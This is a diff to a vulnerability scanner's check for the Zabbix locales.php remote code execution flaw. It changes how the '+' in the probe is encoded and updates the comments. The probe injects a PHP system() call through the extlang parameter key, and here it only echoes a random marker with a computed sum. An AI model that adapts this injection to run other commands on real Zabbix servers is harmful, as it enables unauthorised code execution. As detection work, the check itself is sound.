@@ -6,10 +6,10 @@
 #
 # Detection (QoD 97, confirmed command execution): the Zabbix login page (root and /zabbix) must name
 # Zabbix; then
-#   GET <dir>/locales.php?download=1&langTo=1&extlang[%22.system(%27echo%20NOCTIS<random>$((<a>+<b>))%27).%22]=1
+#   GET <dir>/locales.php?download=1&langTo=1&extlang[%22.system(%27echo%20NOCTIS<random>$((<a>%2b<b>))%27).%22]=1
 # is sent verbatim and the reply must contain NOCTIS<random><a+b>, which only a shell evaluating the key
-# can produce. A page that merely reflects the parameter shows the unexpanded $((a+b)) text. Nothing is
-# written on the target.
+# can produce. A page that merely reflects the parameter shows the unexpanded $((a+b)) text. The only
+# command run is an echo of a marker; the "+" is sent as %2b because PHP decodes a bare "+" as a space.
 #
 # Ported from OpenVAS/Greenbone NVT 2012/gb_zabbix_rce_10_2012.nasl (GPL-2.0-only), which runs
 # "id"-style commands. Improvement over the NVT: a per-run computed marker instead of command-output
@@ -24,7 +24,7 @@ description: |
   requests locales.php with a download request whose extlang key calls system() on an echo of a random
   marker with a shell arithmetic expansion of two random numbers. The vulnerability is reported when the
   reply contains the marker followed by the computed sum, which only a shell evaluating the key can
-  produce. Nothing is written on the target.
+  produce. The only command run is an echo of a marker.
 cves: []
 severity: critical
 category: rce
@@ -43,7 +43,7 @@ steps:
       let b = rand_int(100000, 900000);
       let marker = "NOCTIS" + rand_hex(4);
       #{ cmd: "echo " + marker + "$((" + a.to_string() + "+" + b.to_string() + "))",
-         enc: "echo%20" + marker + "$((" + a.to_string() + "+" + b.to_string() + "))",
+         enc: "echo%20" + marker + "$((" + a.to_string() + "%2b" + b.to_string() + "))",
          token: marker + (a + b).to_string() }
     store_as: q
 
